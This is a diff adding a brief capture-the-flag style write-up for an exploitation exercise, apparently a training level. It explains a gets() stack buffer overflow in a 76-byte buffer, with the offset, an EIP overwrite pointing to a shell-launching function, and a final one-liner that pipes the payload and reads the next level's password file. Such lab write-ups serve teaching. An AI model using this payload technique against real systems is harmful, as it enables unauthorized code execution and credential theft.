@@ -1,0 +1,24 @@
+- Use ghidra to see how the program work
+- main is : 
+```c
+void main(void)
+{
+  char local_50 [76];
+  
+  gets(local_50);
+  return;
+}
+```
+- The exploit is to used the non verification of user input with gets in the local_50.
+    The size of local_50 is limited, if we type more than 76, it will write in pointer of the system.
+- We used gdb and wiremask to know the offset. The offset is the number of caracters before we attempt the pointer of the system.
+- We use this python command to attempt EIP : python -c 'print "A" * 76'
+- The next step is to find out what we write in EIP, by searching info in the executable, we find run() function
+    It launch a shell after saying something
+- We take the adress of the first line of this function, and give it to EIP: python -c 'print "A" * 76 + "\x44\x84\x04\x08"'
+- Now we point to the right adress, we got the print we want, but the shell is closed when we end the program
+- We need to pass the command we want to execute after the python input 
+- FINAL COMMAND : 
+```bash
+(python -c 'print "A" * 76 + "\x44\x84\x04\x08"'; echo cat /home/user/level2/.pass) | ./level1
+```
